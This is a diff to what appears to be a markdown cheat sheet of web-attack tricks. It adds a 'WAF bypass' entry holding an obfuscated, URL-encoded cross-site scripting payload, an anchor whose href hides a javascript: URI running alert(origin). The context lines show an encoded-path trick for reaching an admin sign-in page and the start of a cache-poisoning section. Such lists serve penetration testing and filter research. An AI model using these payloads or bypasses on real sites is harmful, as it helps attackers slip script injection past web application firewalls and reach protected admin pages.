@@ -15,6 +15,10 @@
 `/admin_users/sign_in` ❌<br>
 `/%61dmin_users/sign_in` ✅
 
+## WAF bypass
+`<a%20href%3d'%0Dj%26%2365%3bvas%0Ac%26%23x52%3bipt%0A%0D:alert%2F%2F%8b%26%23x2029%3B%28origin%29'/>Click on Me`
+[source](https://x.com/Zerodaylabowner/status/2128744472418640170)
+
 ## Cache poisoning 
 
 Inject a header the cache doesn't key on but the app uses:
